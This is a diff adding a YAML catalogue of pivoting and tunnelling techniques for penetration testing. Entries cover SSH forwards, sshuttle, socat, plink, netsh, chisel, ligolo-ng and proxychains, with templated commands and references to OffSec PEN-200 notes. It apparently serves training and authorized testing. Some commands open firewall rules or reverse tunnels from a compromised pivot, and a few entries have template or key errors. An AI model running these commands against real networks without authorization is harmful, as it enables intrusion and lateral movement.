@@ -1,0 +1,162 @@
+- id: ssh-local-forward
+  category: pivoting
+  title: SSH local port forward
+  description: Expose a port on the target through a Linux pivot you have SSH access to.
+  roles: [pivot, target]
+  inputs: { lport: "4455", rport: "445" }
+  run_on: pivot
+  when: pivot.os == linux
+  command: ssh -N -L 0.0.0.0:{{lport}}:{{target.ip}}:{{rport}} {{pivot.user|default:kali}}@{{pivot.ip}}
+  tunnel: { tool: ssh, kind: local, from: attacker, to: target, listen: "{{pivot.ip}}:{{lport}}", dest: "{{target.ip}}:{{rport}}" }
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#SSH local port forwarding
+
+- id: ssh-dynamic-socks
+  category: pivoting
+  title: SSH dynamic SOCKS proxy
+  description: Open a SOCKS proxy through a Linux pivot to reach the whole internal network.
+  roles: [pivot]
+  inputs: { socks: "9050" }
+  run_on: attacker
+  command: ssh -N -D 127.0.0.1:{{socks}} {{pivot.user|default:kali}}@{{pivot.ip}}
+  tunnel: { tool: ssh, kind: dynamic, from: attacker, to: pivot, listen: "127.0.0.1:{{socks}}", dest: "{{pivot.ip}} network" }
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#SSH dynamic port forwarding
+
+- id: ssh-remote-forward
+  category: pivoting
+  title: SSH remote port forward
+  description: Forward a port from a pivot back to a listener on your Kali machine.
+  roles: [pivot, target]
+  inputs: { lport: "2345", rport: "445" }
+  run_on: pivot
+  command: ssh -N -R 127.0.0.1:{{lport}}:{{target.ip}}:{{rport}} {{attacker.user|default:kali}}@{{attacker.ip}}
+  tunnel: { tool: ssh, kind: remote, from: pivot, to: attacker, listen: "{{attacker.ip}}:{{lport}}", dest: "{{target.ip}}:{{rport}}" }
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#SSH remote port forwarding
+
+- id: ssh-remote-dynamic
+  category: pivoting
+  title: SSH remote dynamic SOCKS
+  description: Reverse SOCKS proxy from a pivot back to Kali when the pivot cannot be reached inbound.
+  roles: [pivot]
+  inputs: { socks: "9998" }
+  run_on: pivot
+  command: ssh -N -R {{socks}} {{attacker.user|default:kali}}@{{attacker.ip}}
+  tunnel: { tool: ssh, kind: remote-dynamic, from: pivot, to: attacker, listen: "{{attacker.ip}}:{{socks}}", dest: "{{pivot.ip}} network"}
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#SSH remote dynamic port forwarding
+
+- id: sshuttle
+  category: pivoting
+  title: sshuttle transparent proxy
+  description: Route a whole subnet through a Linux pivot without proxychains.
+  roles: [pivot]
+  inputs: { subnet: "172.16.50.0/24" }
+  run_on: attacker
+  command: sshuttle -r {{pivot.user|default:kali}}@{{pivot.ip}} {{subnet}}
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#Using sshuttle
+
+- id: socat-listener-forward
+  category: pivoting
+  title: Socat port forward
+  description: Forward a local listening port to a remote service through a host running socat.
+  roles: [pivot, target]
+  inputs: { lport: "2345", rport: "5423" }
+  run_on: pivot
+  command: socat -ddd TCP-LISTEN:{{lport}},fork TCP:{{target.ip}}:{{rport}}
+  tunnel: { tool: socat, kind: local, from: attacker, to: target, listen: "{{pivot.ip}}:{{lport}}", dest: "{{target.ip}}:{{rport}}" }
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#Port forwarding with Socat
+
+- id: plink-remote
+  category: pivoting
+  title: Plink remote port forward
+  description: Forward a port from a Windows pivot back to Kali using plink.
+  roles: [pivot, target]
+  inputs: { lport: "9833", rport: "3389" }
+  run_on: pivot
+  when: pivot.os == windows
+  command: cmd.exe /c echo y | plink.exe -ssh -l {{attacker.user|default:kali}} -pw {{attacker.pass}} -R 127.0.0.1:{{lport}}:{{target.ip}}:{{rport}} {{attacker.ip}}
+  tunnel: { tool: plink, kind: remote, from: pivot, to: attacker, listen: "{{attacker.ip}}:{{lport}}", dest: "{{target.ip}}:{{rport}}" }
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#Plink
+
+- id: netsh-portproxy
+  category: pivoting
+  title: Netsh portproxy
+  description: Native Windows port forward on a pivot using netsh interface portproxy.
+  roles: [pivot, target]
+  inputs: { lport: "2222", rport: "22" }
+  run_on: pivot
+  when: pivot.os == windows
+  steps:
+    - on: pivot
+      label: Add forward
+      cmd: netsh interface portproxy add v4tov4 listenport={{lport}} listenaddress={{pivot.ip}} connectport={{port}} connectaddress={{target.ip}}
+    - on: pivot
+      label: Open firewall
+      cmd: netsh advfirewall firewall add rule name="forward {{lport}}" protocol=TCP dir=in localip={{pivot.ip}} localport={{lport}} action=allow
+    - on: pivot
+      label: Remove when done
+      cmd: netsh interface portproxy del v4tov4 listenport={{lport}} listenaddress={{pivot.ip}}
+  tunnel: { tool: netsh, kind: local, from: attacker, to: target, listen: "{{pivot.ip}}:{{lport}}", dest: "{{target.ip}}:{{rport}}" }
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#Netsh
+
+- id: chisel-reverse-socks
+  category: pivoting
+  title: Chisel reverse SOCKS proxy
+  description: Reverse SOCKS proxy from a pivot back to a chisel server on Kali, used with proxychains.
+  roles: [pivot]
+  inputs: { server_port: "8080", socks: "1080" }
+  steps:
+    - on: attacker
+      label: Server on Kali
+      cmd: chisel server -p {{server_port}} --reverse
+    - on: pivot
+      label: Client on pivot
+      cmd: ./chisel client {{attacker.ip}}:{{server_port}} R:{{socks}}:socks
+  tunnel: { tool: chisel, kind: reverse-dynamic, from: pivot, to: attacker, listen: "127.0.0.1:{{socks}}", dest: "{{pivot.ip}} network"}
+  source: OffSec Pen-200/20. Tunneling Through Deep Packet Inspection.md
+
+- id: chisel-reverse-forward
+  category: pivoting
+  title: Chisel reverse port forward
+  description: Forward a single internal service back to a local port on Kali through chisel.
+  roles: [pivot, target]
+  inputs: { server_port: "8080", lport: "3389", rport: "3389" }
+  steps:
+    - on: attacker
+      label: Server on Kali
+      cmd: chisel server -p {{server_port}} --reverse
+    - on: pivot
+      label: Client on pivot
+      cmd: ./chisel client {{attacker.ip}}:{{server_port}} R:{{lport}}:{{target.ip}}:{{rport}}
+  tunnel: { tool: chisel, kind: remote, from: pivot, to: attacker, listen: "127.0.0.1:{{lport}}", dest: "{{target.ip}}:{{rport}}" }
+  source: OffSec Pen-200/20. Tunneling Through Deep Packet Inspection.md
+
+- id: ligolo-agent
+  category: pivoting
+  title: Ligolo-ng tunnel
+  description: Set uop a ligolo-ng proxy and agent for a userland network interface into the internal subnet.
+  roles: [pivot]
+  inputs: { listen_port: "11601", subnet: "172.16.50.0/24" }
+  steps:
+    - on: attacker
+      label: Start interface
+      cmd: sudo ip tuntap add user {{attacker.user|default:kali}} mode tun ligolo && sudo ip link set ligolo up
+    - on: attacker
+      label: Proxy on Kali
+      cmd: ./proxy -selfcert -laddr 0.0.0.0:{{listen_port}}
+    - on: pivot:
+      label: Agent on pivot
+      cmd: ./agent -connect {{attacker.ip}}:{{listen_port}} -ignore-cert
+    - on: attacker:
+      label: Route subnet in ligolo session
+      cmd: sudo ip route add {{subnet}} dev ligolo
+  tunnel: { tool: ligolo-ng, kind: dynamic, from: attacker, to: pivot, listen: "ligolo iface", dest: "{{subnet}}" }
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md
+
+- id: proxychains-run
+  category: pivoting
+  title: Run a tool through proxychains
+  description: Prefix any TCP connect tool to send it through the active SOCKS proxy.
+  roles: [target]
+  inputs: { tool: "nmap -vvv -sT -Pn", args: "-p 445" }
+  run_on: attacker
+  command: proxychains {{tool}} {{args}} {{target.ip}}
+  source: OffSec Pen-200/19. Port Redirection and SSH Tunneling.md#SSH dynamic port forwarding
